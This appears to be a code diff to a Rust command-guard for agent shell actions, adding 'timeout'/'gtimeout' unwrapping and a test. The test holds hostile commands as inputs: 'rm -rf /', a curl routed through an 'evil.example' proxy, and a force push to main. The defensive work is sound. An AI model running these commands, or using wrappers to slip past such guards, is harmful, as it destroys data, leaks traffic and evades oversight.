@@ -2035,7 +2035,10 @@ pub(crate) fn command_binary_and_args(tokens: &[String]) -> Option<(&str, &[Stri
             .next()
             .unwrap_or(tok.as_str())
             .trim_start_matches('\\');
-        if matches!(bin, "sudo" | "env" | "command" | "nice" | "nohup" | "time") {
+        if matches!(
+            bin,
+            "sudo" | "env" | "command" | "nice" | "nohup" | "time" | "timeout" | "gtimeout"
+        ) {
             i += 1;
             while let Some(flag) = tokens.get(i) {
                 if flag == "--" {
@@ -2056,9 +2059,15 @@ pub(crate) fn command_binary_and_args(tokens: &[String]) -> Option<(&str, &[Stri
                     ),
                     "nice" => matches!(flag.as_str(), "-n" | "--adjustment"),
                     "time" => matches!(flag.as_str(), "-o" | "-f"),
+                    "timeout" | "gtimeout" => {
+                        matches!(flag.as_str(), "-k" | "--kill-after" | "-s" | "--signal")
+                    }
                     _ => false,
                 };
                 i += if takes_value { 2 } else { 1 };
+            }
+            if matches!(bin, "timeout" | "gtimeout") && tokens.get(i).is_some() {
+                i += 1;
             }
             continue;
         }
@@ -2916,5 +2925,70 @@ mod tests {
         }));
         assert_eq!(fields.command.as_deref(), Some("rm -rf /"));
         assert_eq!(fields.target, "/etc/passwd");
+    }
+
+    #[test]
+    fn timeout_and_gtimeout_wrappers_unwrap_for_egress_and_hard_deny() {
+        // 1. `timeout 10 curl api.example.com` caught by `is_shell_network_egress`.
+        assert!(space::taint::is_shell_network_egress(
+            "timeout 10 curl api.example.com"
+        ));
+        assert!(space::taint::is_shell_network_egress(
+            "gtimeout --foreground -v -- 5s xh api.example.com"
+        ));
+
+        // 2. `timeout -s KILL 5 curl -xevil.example:8080 https://api.allowed.example/ok`
+        // caught by `extract_all_egress_hosts` and denied under AllowlistOnly.
+        let proxy_cmd = "timeout -s KILL 5 curl -xevil.example:8080 https://api.allowed.example/ok";
+        let hosts = extract_all_egress_hosts("shell", proxy_cmd, Some(proxy_cmd), None);
+        assert!(
+            hosts.iter().any(|h| h == "evil.example"),
+            "expected evil.example in extracted hosts, got {hosts:?}"
+        );
+        let allow_policy = OrgAutonomyPolicy {
+            egress_mode: EgressMode::AllowlistOnly,
+            allowed_egress_domains: vec!["*.allowed.example".to_owned()],
+            ..OrgAutonomyPolicy::default()
+        };
+        let proxy_outcome = evaluate_action(
+            "shell",
+            proxy_cmd,
+            Some(proxy_cmd),
+            "",
+            EvalContext {
+                policy: Some(&allow_policy),
+                ..EvalContext::default()
+            },
+        );
+        assert!(
+            matches!(
+                proxy_outcome,
+                CheckOutcome::HardDeny {
+                    category: "egress_allowlist",
+                    ..
+                }
+            ),
+            "expected egress_allowlist HardDeny, got {proxy_outcome:?}"
+        );
+
+        // 3. `timeout 10 rm -rf /` caught by `is_destructive_rm` / HardDeny.
+        let rm_cmd = "timeout 10 rm -rf /";
+        assert!(matches!(
+            eval("shell", rm_cmd, Some(rm_cmd), ""),
+            CheckOutcome::HardDeny {
+                category: "destructive_shell",
+                ..
+            }
+        ));
+
+        // 4. `gtimeout -k 2s 10 git push --force origin main` caught by `is_force_push_main`.
+        let push_cmd = "gtimeout -k 2s 10 git push --force origin main";
+        assert!(matches!(
+            eval("shell", push_cmd, Some(push_cmd), ""),
+            CheckOutcome::HardDeny {
+                category: "force_push_main",
+                ..
+            }
+        ));
     }
 }
